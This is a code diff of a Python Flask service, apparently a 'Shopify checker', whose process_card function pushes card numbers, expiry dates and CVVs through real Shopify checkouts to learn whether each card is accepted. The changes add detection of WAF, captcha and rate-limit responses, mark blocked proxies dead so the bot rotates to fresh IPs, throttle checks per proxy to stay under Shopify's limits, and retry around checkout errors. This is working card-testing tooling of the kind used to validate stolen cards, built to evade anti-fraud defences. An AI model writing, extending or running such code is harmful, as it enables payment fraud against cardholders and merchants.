+                if looks_like_block_or_throttle(text):
+                    _why = "throttle/WAF"
+                    if "too many" in _low or "rate" in _low: _why = "rate-limit"
+                    elif "captcha" in _low: _why = "captcha"
+                    return False, f"PROXY_BLOCKED (no token: {_why})", gateway, variant_price_fallback, currency
+                # Page loaded but token absent — report size + what we saw.
+                _diag = "no-token-page"
+                if "<html" not in _low and "<!doctype" not in _low:
+                    _diag = "non-html/no-token"
+                return False, f"Failed to get session token ({_diag}, len={len(text or '')})", gateway, variant_price_fallback, currency
 
             unesc = text.replace("&quot;", '"').replace("&amp;", "&").replace("&#39;", "'")
             
@@ -1589,8 +1876,10 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                         print(f"[currency] 🔧 {currency} → {html_currency} (from checkout HTML)")
                         currency = html_currency
 
-            unesc = text.replace("&quot;", '"').replace("&amp;", "&").replace("&#39;", "'")
-            
+            # Address country must follow the FINAL presentment currency
+            # (the checkout HTML is authoritative; cart.js can be a stale
+            # geo-session artifact like INR-vs-USD). Mismatch here triggers
+            # BUYER_IDENTITY_PRESENTMENT_CURRENCY_DOES_NOT_MATCH.
             addr = pick_addr(currency)
             country_code = addr["countryCode"]
 
@@ -1672,6 +1961,7 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
             delivery_strategy = ""
             no_delivery_mode = not cart_requires_shipping
             checkpoint_data = None
+            _invalid_var_retried = False
 
             # 🔥 FIX: delivery address needs to be a partialStreetAddress, not "any"
             initial_delivery = {
@@ -1688,7 +1978,7 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                         "options": {}
                     },
                     "targetMerchandiseLines": {"any": True},
-                    "deliveryMethodTypes": ["SHIPPING"],
+                    "deliveryMethodTypes": ["NONE"] if no_delivery_mode else ["SHIPPING"],
                     "expectedTotalPrice": {"any": True}, 
                     "destinationChanged": True
                 }],
@@ -1697,6 +1987,10 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                 "prefetchShippingRatesStrategy": None, 
                 "supportsSplitShipping": True,
             }
+            if no_delivery_mode:
+                # Digital-only cart: a NONE delivery line must not carry a
+                # shipping address or a SHIPPING strategy.
+                initial_delivery["deliveryLines"] = [_delivery_none_line(None)]
 
             # ── Proposal variables
             # 🔥 FIX: For P1, do not send stableId, let Shopify figure it out.
@@ -1763,11 +2057,11 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                 checkout_html=text, checkout_origin=checkout_origin,
                 build_id=build_id, profile=profile)
 
-            if resp_text == "Change Proxy":
-                return False, "Change Proxy", gateway, variant_price_fallback, currency
+            if resp_text == "PROXY_BLOCKED":
+                return False, "PROXY_BLOCKED", gateway, variant_price_fallback, currency
             _log_aux_signals("P1", resp_text)
             if is_waf_block(resp_text):
-                return False, "Change Proxy (WAF on P1)", gateway, variant_price_fallback, currency
+                return False, "PROXY_BLOCKED (WAF on P1)", gateway, variant_price_fallback, currency
             if is_captcha_required(resp_text):
                 real_err = extract_real_error_from_text(resp_text)
                 return False, f"CAPTCHA: {real_err or 'REQUIRED'}", gateway, variant_price_fallback, currency
@@ -1775,9 +2069,9 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
             try:
                 resp_json = json.loads(resp_text)
             except json.JSONDecodeError:
-                if _looks_like_connection_error(resp_text):
-                    return False, "Change Proxy", gateway, variant_price_fallback, currency
-                return False, "Bad proposal#1 response", gateway, variant_price_fallback, currency
+                if _looks_like_connection_error(resp_text) or looks_like_block_or_throttle(resp_text):
+                    return False, "PROXY_BLOCKED", gateway, variant_price_fallback, currency
+                return False, "Failed to parse proposal response", gateway, variant_price_fallback, currency
             if "errors" in resp_json:
                 return False, f"GraphQL Error: {resp_json['errors'][0].get('message', 'unknown')}", \
                        gateway, variant_price_fallback, currency
@@ -1788,19 +2082,67 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
             if rtype == "CheckpointDenied":
                 return False, "Checkpoint Denied", gateway, variant_price_fallback, currency
             if rtype == "Throttled":
-                wait = float(result.get("pollAfter") or 2.0)
+                wait = _safe_poll_seconds(result.get("pollAfter"))
                 await asyncio.sleep(max(wait, 1.5))
                 return False, "Throttled", gateway, variant_price_fallback, currency
             if rtype == "NegotiationResultFailed":
                 print(f"\n[P1] ❌ NegotiationResultFailed — FULL RESPONSE:")
                 print(json.dumps(resp_json, indent=2)[:1500]) # Print first 1500 chars
-                
+
                 errors = result.get("errors") or []
                 for err in errors:
                     print(f"[P1] ⚠️ Error Code: {err.get('code')} | Message: {err.get('localizedMessage')}")
-                
+
                 real_err = extract_real_error_from_text(resp_text)
-                return False, real_err or "NEGOTIATION_FAILED", gateway, variant_price_fallback, currency
+
+                # 🔥 FIX: cold checkout sessions can reject the first proposal with
+                # INVALID_VARIABLE (an unmapped/unsynced negotiation field on the raw
+                # cold session). It is a store/session quirk, NOT a card verdict. Retry
+                # the proposal once in-session so we surface the real auth result.
+                _err_upper = (str(real_err) or "").upper()
+                if "INVALID_VARIABLE" in _err_upper and not _invalid_var_retried:
+                    _invalid_var_retried = True
+                    print("[P1] 🔁 INVALID_VARIABLE cold-session — retrying proposal in-session")
+                    await asyncio.sleep(0.8)
+                    # Drop any half-populated negotiation state so the retry is clean
+                    proposal_variables.pop("checkpointData", None)
+                    proposal_variables["queueToken"] = queueToken or ""
+                    response, resp_text = await gql(
+                        session, "Proposal", headers, proposal_payload, proxy,
+                        checkout_html=text, checkout_origin=checkout_origin,
+                        build_id=build_id, profile=profile)
+                    if resp_text == "PROXY_BLOCKED":
+                        return False, "PROXY_BLOCKED", gateway, variant_price_fallback, currency
+                    if is_waf_block(resp_text):
+                        return False, "PROXY_BLOCKED (WAF on P1-retry)", gateway, variant_price_fallback, currency
+                    try:
+                        resp_json = json.loads(resp_text)
+                    except json.JSONDecodeError:
+                        if looks_like_block_or_throttle(resp_text):
+                            return False, "PROXY_BLOCKED", gateway, variant_price_fallback, currency
+                        return False, "Failed to parse proposal response", gateway, variant_price_fallback, currency
+                    if "errors" in resp_json:
+                        return False, f"GraphQL Error: {resp_json['errors'][0].get('message', 'unknown')}", \
+                               gateway, variant_price_fallback, currency
+                    result = (resp_json.get("data", {}).get("session", {})
+                              .get("negotiate", {}).get("result", {})) or {}
+                    rtype = result.get("__typename", "")
+                    if rtype == "NegotiationResultFailed":
+                        real_err = extract_real_error_from_text(resp_text)
+                        return False, real_err or "NEGOTIATION_FAILED", gateway, variant_price_fallback, currency
+                    checkpoint_data = result.get("checkpointData")
+                    if result.get("queueToken"):
+                        queueToken = result["queueToken"]
+                        headers["x-checkout-queue-token"] = queueToken
+                        proposal_variables["queueToken"] = queueToken
+                    if checkpoint_data:
+                        proposal_variables["checkpointData"] = checkpoint_data
+                    seller = result.get("sellerProposal") or {}
+                    _d = seller.get("delivery") or {}
+                    dtype = _d.get("__typename", "")
+                    print(f"[P1-retry] ✅ dtype={dtype!r}")
+                else:
+                    return False, real_err or "NEGOTIATION_FAILED", gateway, variant_price_fallback, currency
 
             checkpoint_data = result.get("checkpointData")
             if result.get("queueToken"):
@@ -1862,11 +2204,11 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                     session, "Proposal", headers, proposal_payload, proxy,
                     checkout_html=text, checkout_origin=checkout_origin,
                     build_id=build_id, profile=profile)
-                if resp_text == "Change Proxy":
-                    return False, "Change Proxy", gateway, variant_price_fallback, currency
+                if resp_text == "PROXY_BLOCKED":
+                    return False, "PROXY_BLOCKED", gateway, variant_price_fallback, currency
                 _log_aux_signals("P1-retry", resp_text)
                 if is_waf_block(resp_text):
-                    return False, "Change Proxy (WAF on P1-retry)", gateway, variant_price_fallback, currency
+                    return False, "PROXY_BLOCKED (WAF on P1-retry)", gateway, variant_price_fallback, currency
                 if is_captcha_required(resp_text):
                     return False, "CARD_DECLINED", gateway, variant_price_fallback, currency
                 try:
@@ -1890,6 +2232,65 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                     if _sid: negotiated_stable_id = _sid
                 except Exception:
                     pass
+
+            # 🔥 FIX: If Shopify reports delivery Unavailable but the item is
+            # marked shipping-required, retry the proposal asking for a NONE
+            # delivery method. Some "digital/physical mix" stores only resolve
+            # a total under a digital-style line; blindly waiting yields
+            # TOTAL_NOT_RESOLVED / DELIVERY_UNAVAILABLE forever.
+            if dtype == "UnavailableTerms" and not no_delivery_mode:
+                try:
+                    _none_payload = {
+                        "variables": {
+                            **proposal_variables,
+                            "delivery": {
+                                "deliveryLines": [_delivery_none_line(negotiated_stable_id)],
+                                "noDeliveryRequired": [],
+                                "useProgressiveRates": True,
+                                "prefetchShippingRatesStrategy": None,
+                                "interfaceFlow": "SHOPIFY",
+                                "supportsSplitShipping": True,
+                            },
+                        },
+                        "operationName": "Proposal",
+                    }
+                    _r_none, _nresp_text = await gql(
+                        session, "Proposal", headers, _none_payload, proxy,
+                        checkout_html=text, checkout_origin=checkout_origin,
+                        build_id=build_id, profile=profile)
+                    _nt = _nresp_text
+                    if not _nt or _nt == "PROXY_BLOCKED":
+                        raise ValueError("none-retry no body")
+                    _nj = json.loads(_nt)
+                    _nr = (_nj.get("data", {}).get("session", {})
+                           .get("negotiate", {}).get("result", {})) or {}
+                    _ns = _nr.get("sellerProposal") or {}
+                    _nd = _ns.get("delivery") or {}
+                    _ndt = _nd.get("__typename", "")
+                    _nct = (_positive_amount((_ns.get("checkoutTotal") or {}).get("value", {}).get("amount"))
+                            or _positive_amount((_ns.get("total") or {}).get("value", {}).get("amount")))
+                    print(f"[P1-none] dtype={_ndt!r} total={_nct!r}")
+                    if _ndt == "FilledDeliveryTerms" or _nct:
+                        no_delivery_mode = True
+                        if _nr.get("queueToken"):
+                            queueToken = _nr["queueToken"]
+                            headers["x-checkout-queue-token"] = queueToken
+                            proposal_variables["queueToken"] = queueToken
+                        if _nr.get("checkpointData"):
+                            checkpoint_data = _nr["checkpointData"]
+                            proposal_variables["checkpointData"] = checkpoint_data
+                        _namt = _extract_amounts_from_seller(_ns)
+                        if _namt["checkout_total"]: checkout_total = _namt["checkout_total"]
+                        if _namt["total"]: total_amount = _namt["total"]
+                        if _namt["payment_identifier"]: payment_identifier = _namt["payment_identifier"]
+                        if _namt["gateway"]: gateway = _namt["gateway"]
+                        if _namt["payment_stable_id"]: payment_stable_id = _namt["payment_stable_id"]
+                        if _namt["payment_due_at"] is not None: payment_due_at = _namt["payment_due_at"]
+                        if _namt["payment_special"]: payment_special = _namt["payment_special"]
+                        if _namt["flexibility_terms"]: flexibility_terms = _namt["flexibility_terms"]
+                        delivery_unavailable = False
+                except Exception as _e_none:
+                    print(f"[P1-none] skip: {str(_e_none)[:80]}")
 
             if no_delivery_mode:
                 active_delivery_input = {
@@ -1942,11 +2343,11 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                 checkout_html=text, checkout_origin=checkout_origin,
                 build_id=build_id, profile=profile)
 
-            if resp_text == "Change Proxy":
-                return False, "Change Proxy", gateway, variant_price_fallback, currency
+            if resp_text == "PROXY_BLOCKED":
+                return False, "PROXY_BLOCKED", gateway, variant_price_fallback, currency
             _log_aux_signals("P2", resp_text)
             if is_waf_block(resp_text):
-                return False, "Change Proxy (WAF on P2)", gateway, variant_price_fallback, currency
+                return False, "PROXY_BLOCKED (WAF on P2)", gateway, variant_price_fallback, currency
             if is_captcha_required(resp_text):
                 return False, "CARD_DECLINED", gateway, variant_price_fallback, currency
 
@@ -1954,7 +2355,7 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                 _dj = json.loads(resp_text)
             except Exception:
                 if _looks_like_connection_error(resp_text):
-                    return False, "Change Proxy", gateway, variant_price_fallback, currency
+                    return False, "PROXY_BLOCKED", gateway, variant_price_fallback, currency
                 return False, "Delivery parse error", gateway, variant_price_fallback, currency
             if "errors" in _dj:
                 return False, f"Delivery error: {_dj['errors'][0].get('message')}", \
@@ -1983,6 +2384,8 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
             payment_stable_id = amt["payment_stable_id"]
             payment_due_at = amt["payment_due_at"]
             payment_special = amt["payment_special"]
+            flexibility_terms = amt["flexibility_terms"]
+            delivery_unavailable = ((_s2.get("delivery") or {}).get("__typename") == "UnavailableTerms")
 
             print(f"[amount] P2: checkout={checkout_total!r} total={total_amount!r}")
 
@@ -1995,11 +2398,11 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                         session, "Proposal", headers, proposal_payload, proxy,
                         checkout_html=text, checkout_origin=checkout_origin,
                         build_id=build_id, profile=profile)
-                    if resp_text == "Change Proxy":
-                        return False, "Change Proxy", gateway, variant_price_fallback, currency
+                    if resp_text == "PROXY_BLOCKED":
+                        return False, "PROXY_BLOCKED", gateway, variant_price_fallback, currency
                     _log_aux_signals(f"P2-poll#{_tp+1}", resp_text)
                     if is_waf_block(resp_text):
-                        return False, "Change Proxy (WAF on total-poll)", gateway, variant_price_fallback, currency
+                        return False, "PROXY_BLOCKED (WAF on total-poll)", gateway, variant_price_fallback, currency
                     if is_captcha_required(resp_text):
                         return False, "CARD_DECLINED", gateway, variant_price_fallback, currency
                     try:
@@ -2022,6 +2425,8 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                         if amt["payment_stable_id"]: payment_stable_id = amt["payment_stable_id"]
                         if amt["payment_due_at"]: payment_due_at = amt["payment_due_at"]
                         if amt["payment_special"]: payment_special = amt["payment_special"]
+                        if amt["flexibility_terms"]: flexibility_terms = amt["flexibility_terms"]
+                        delivery_unavailable = ((_s_tp.get("delivery") or {}).get("__typename") == "UnavailableTerms")
                         if _positive_amount(checkout_total) or _positive_amount(total_amount):
                             break
                     except Exception as e:
@@ -2030,6 +2435,12 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
 
             final_total = (_positive_amount(checkout_total) or _positive_amount(total_amount))
             if final_total is None:
+                # Total stayed an AnyConstraint => Shopify never resolved
+                # delivery terms (usually `UnavailableTerms` because the
+                # shipping address/market can't ship this item). Surface
+                # that instead of a blind TOTAL_NOT_RESOLVED.
+                if delivery_unavailable:
+                    return False, "DELIVERY_UNAVAILABLE", gateway, variant_price_fallback, currency
                 return False, "TOTAL_NOT_RESOLVED", gateway, variant_price_fallback, currency
             try: final_total = f"{float(final_total):.2f}"
             except (ValueError, TypeError): pass
@@ -2090,7 +2501,7 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                     last_err = f"PCI error: {e}"; await asyncio.sleep(1.0)
             if not token:
                 if last_err and _looks_like_connection_error(last_err):
-                    return False, "Change Proxy", gateway, final_total, currency
+                    return False, "PROXY_BLOCKED", gateway, final_total, currency
                 return False, last_err or "PCI failed", gateway, final_total, currency
             print(f"[vault] ✅ {time.time()-t0:.2f}s token={token[:30]}...")
 
@@ -2117,11 +2528,11 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                 checkout_html=text, checkout_origin=checkout_origin,
                 build_id=build_id, profile=profile)
 
-            if resp_text3 == "Change Proxy":
-                return False, "Change Proxy", gateway, final_total, currency
+            if resp_text3 == "PROXY_BLOCKED":
+                return False, "PROXY_BLOCKED", gateway, final_total, currency
             _log_aux_signals("P3", resp_text3)
             if is_waf_block(resp_text3):
-                return False, "Change Proxy (WAF on P3)", gateway, final_total, currency
+                return False, "PROXY_BLOCKED (WAF on P3)", gateway, final_total, currency
             if is_captcha_required(resp_text3):
                 return False, "CARD_DECLINED", gateway, final_total, currency
 
@@ -2146,6 +2557,7 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                 if amt3["payment_stable_id"]: payment_stable_id = amt3["payment_stable_id"]
                 if amt3["payment_due_at"] is not None: payment_due_at = amt3["payment_due_at"]
                 if amt3["payment_special"]: payment_special = amt3["payment_special"]
+                if amt3["flexibility_terms"]: flexibility_terms = amt3["flexibility_terms"]
                 new_total = (_positive_amount(amt3["checkout_total"])
                              or _positive_amount(amt3["total"]))
                 if new_total:
@@ -2246,13 +2658,13 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                                               headers=headers, json=submit_payload, proxy=proxy, timeout=45)
                 submit_text = response.text
             except Exception as e:
-                return False, f"Change Proxy", gateway, final_total, currency
+                return False, f"PROXY_BLOCKED", gateway, final_total, currency
 
-            if submit_text == "Change Proxy":
-                return False, "Change Proxy", gateway, final_total, currency
+            if submit_text == "PROXY_BLOCKED":
+                return False, "PROXY_BLOCKED", gateway, final_total, currency
             _log_aux_signals("submit", submit_text)
             if is_waf_block(submit_text):
-                return False, "Change Proxy (WAF on submit)", gateway, final_total, currency
+                return False, "PROXY_BLOCKED (WAF on submit)", gateway, final_total, currency
             if is_captcha_required(submit_text):
                 return False, "CARD_DECLINED", gateway, final_total, currency
 
@@ -2265,11 +2677,11 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                     session, "Proposal", headers, proposal_payload, proxy,
                     checkout_html=text, checkout_origin=checkout_origin,
                     build_id=build_id, profile=profile)
-                if resp_text == "Change Proxy":
-                    return False, "Change Proxy", gateway, final_total, currency
+                if resp_text == "PROXY_BLOCKED":
+                    return False, "PROXY_BLOCKED", gateway, final_total, currency
                 _log_aux_signals("tax-retry-proposal", resp_text)
                 if is_waf_block(resp_text):
-                    return False, "Change Proxy (WAF on tax-retry)", gateway, final_total, currency
+                    return False, "PROXY_BLOCKED (WAF on tax-retry)", gateway, final_total, currency
                 if is_captcha_required(resp_text):
                     return False, "CARD_DECLINED", gateway, final_total, currency
                 try:
@@ -2305,8 +2717,8 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                         session, "SubmitForCompletion", headers, submit_payload, proxy,
                         checkout_html=text, checkout_origin=checkout_origin,
                         build_id=build_id, profile=profile)
-                    if submit_text == "Change Proxy":
-                        return False, "Change Proxy", gateway, final_total, currency
+                    if submit_text == "PROXY_BLOCKED":
+                        return False, "PROXY_BLOCKED", gateway, final_total, currency
                     _log_aux_signals("submit-tax-retry", submit_text)
                     if is_captcha_required(submit_text):
                         return False, "CARD_DECLINED", gateway, final_total, currency
@@ -2321,8 +2733,8 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
             try:
                 sjr = json.loads(submit_text)
             except json.JSONDecodeError:
-                if _looks_like_connection_error(submit_text):
-                    return False, "Change Proxy", gateway, final_total, currency
+                if _looks_like_connection_error(submit_text) or looks_like_block_or_throttle(submit_text):
+                    return False, "PROXY_BLOCKED", gateway, final_total, currency
                 real_err = extract_real_error_from_text(submit_text)
                 return False, real_err or "Bad submit response", gateway, final_total, currency
             if "errors" in sjr:
@@ -2364,7 +2776,7 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
             elif result_type == "TooManyRequests":
                 return False, "TOO_MANY_REQUESTS", gateway, final_total, currency
             elif result_type == "Throttled":
-                wait = float(submit_data.get("pollAfter") or 2.0)
+                wait = _safe_poll_seconds(submit_data.get("pollAfter"))
                 await asyncio.sleep(max(wait, 1.5))
                 return False, "Throttled", gateway, final_total, currency
             elif result_type == "CheckpointDenied":
@@ -2401,8 +2813,8 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                     final_text = '{"errors":[{"message":"poll timeout"}]}'
                     response = None
 
-                if final_text == "Change Proxy":
-                    return False, "Change Proxy", gateway, total_price, currency
+                if final_text == "PROXY_BLOCKED":
+                    return False, "PROXY_BLOCKED", gateway, total_price, currency
                 if response is not None and response.status_code == 429:
                     await asyncio.sleep(_throttle_wait(response, RECEIPT_POLL_DELAY))
                     continue
@@ -2416,7 +2828,7 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                     pj = json.loads(final_text)
                 except json.JSONDecodeError:
                     if _looks_like_connection_error(final_text):
-                        return False, "Change Proxy", gateway, total_price, currency
+                        return False, "PROXY_BLOCKED", gateway, total_price, currency
                     # Non-JSON response — only then check for actual CAPTCHA
                     if is_captcha_required(final_text):
                         return False, "CARD_DECLINED", gateway, total_price, currency
@@ -2483,7 +2895,7 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
         err_str = str(e)
         print(f"{tag} EXC {type(e).__name__}: {err_str[:200]}")
         if _looks_like_connection_error(err_str):
-            return False, "Change Proxy", gateway, variant_price_fallback, currency
+            return False, "PROXY_BLOCKED", gateway, variant_price_fallback, currency
         if not any(x in err_str.lower() for x in
                    ("clientresponseerror", "contenten", "brotli", "timeout")):
             traceback.print_exc()
@@ -2530,12 +2942,51 @@ def shopify_checker():
         except ValueError as e:
             return _pretty({"error": str(e), "Status": False}, 400)
 
-        print(f"\n[REQ] 🚀 site={site} cc={cc[:6]}*** proxy={bool(proxy_str)} variant={variant_id}")
+        print(f"\n[REQ] 🚀 site={site} cc=[redacted] proxy={bool(proxy_str)} variant={variant_id}")
+
+        # Per-proxy key: serialize checks that share the same proxy IP so a
+        # single IP never exceeds Shopify's rate limit. Distinct proxies run
+        # in parallel. Direct (no proxy) checks share one key ("__direct__").
+        _pkey = (proxy_str.strip() if (proxy_str and proxy_str.strip()) else "__direct__")
+
+        # If this proxy IP is currently blacklisted (throttled recently),
+        # fail fast → the bot rotates to a fresh IP.
+        if _proxy_is_dead(_pkey):
+            elapsed = time.time() - start
+            return _pretty({
+                "CC": "[redacted-card]", "Currency": "USD", "Gateway": "UNKNOWN",
+                "Price": 0.0, "Proxy": "provided" if proxy_str else "direct",
+                "PriceUSD": 0.0, "FXRate": 1.0, "FXLive": True,
+                "Response": "PROXY_BLOCKED (cooling down)", "Status": False,
+                "cc": "[redacted-card]", "Time": f"{elapsed:.2f}s",
+            })
+
+        _psem = _proxy_sem(_pkey)
 
         loop = asyncio.new_event_loop()
         try:
-            success, message, gateway, price, currency = loop.run_until_complete(
-                process_card(cc, mes, ano, cvv, site, variant_id, proxy_str))
+            # Global cap (protects the box) + per-proxy cap (protects each IP
+            # from Shopify rate-limiting).
+            _CHECK_SEMAPHORE.acquire()
+            try:
+                _psem.acquire()
+                try:
+                    success, message, gateway, price, currency = loop.run_until_complete(
+                        process_card(cc, mes, ano, cvv, site, variant_id, proxy_str))
+                    # If the result is a throttle/block/no-token signal, mark
+                    # this proxy dead so it isn't reused until cooldown.
+                    _u = str(message or "").upper()
+                    if (not success) and any(k in _u for k in (
+                        "PROXY_BLOCKED", "NO TOKEN", "RATE-LIMIT", "THROTTLE",
+                        "TIMEOUT", "IP BLOCKED", "SERVER DISCONNECT",
+                        "FAILED TO GET CHECKOUT URL", "FAILED TO GET SESSION TOKEN",
+                        "TOO SLOW",
+                    )):
+                        _proxy_mark_dead(_pkey)
+                finally:
+                    _psem.release()
+            finally:
+                _CHECK_SEMAPHORE.release()
         finally:
             loop.close()
 
@@ -2545,18 +2996,23 @@ def shopify_checker():
             print(f"[REQ] ❌ RAW: {str(message)[:400]}")
         try: pf = float(str(price).replace(",", ""))
         except (ValueError, TypeError): pf = 0.0
-        print(f"[REQ] 🏁 {elapsed:.2f}s | {clean} | {pf} {currency} | status={success}")
+        price_usd, fx_rate, fx_live = to_usd(pf, currency)
+        print(f"[REQ] 🏁 {elapsed:.2f}s | {clean} | {pf} {currency} (~${price_usd} USD) | status={success}")
         return _pretty({
-            "Gateway": gateway, "Price": pf, "Currency": currency,
+            "CC": "[redacted-card]", "Currency": currency, "Gateway": gateway,
+            "Price": pf, "Proxy": "provided" if proxy_str else "direct",
+            "PriceUSD": price_usd, "FXRate": fx_rate, "FXLive": fx_live,
             "Response": clean, "Status": success,
-            "cc": cc_string, "Time": f"{elapsed:.2f}s",
+            "cc": "[redacted-card]", "Time": f"{elapsed:.2f}s",
         })
     except Exception as e:
         elapsed = time.time() - start
         return _pretty({
             "error": str(e), "Status": False, "Gateway": "UNKNOWN",
-            "Price": 0.0, "Currency": "USD", "Response": f"ERROR: {str(e)}",
-            "cc": request.args.get("cc", ""), "Time": f"{elapsed:.2f}s",
+            "CC": "[redacted-card]", "Currency": "USD", "Price": 0.0,
+            "Proxy": "provided" if request.args.get("proxy") else "direct",
+            "Response": f"ERROR: {str(e)}",
+            "cc": "[redacted-card]", "Time": f"{elapsed:.2f}s",
         }, 500)
 
 
@@ -2620,8 +3076,8 @@ if __name__ == "__main__":
     import logging
     logging.getLogger("werkzeug").setLevel(logging.ERROR)
 
-    port = int(os.environ.get("PORT", 5000))
-    host = os.environ.get("HOST", "0.0.0.0")
+    port = 5000
+    host = "0.0.0.0"
 
     uv_status = "active" if "uvloop" in sys.modules else "inactive"
     print("=" * 70)
@@ -2636,7 +3092,7 @@ if __name__ == "__main__":
     print("=" * 70)
 
     try:
-        app.run(host=host, port=port, debug=False, threaded=True, use_reloader=False)
+        app.run(host="0.0.0.0", port=5000, debug=False)
     except OSError as e:
         if "Address already in use" in str(e):
             print(f"\n[FATAL] Port {port} occupied — fuser -k {port}/tcp")
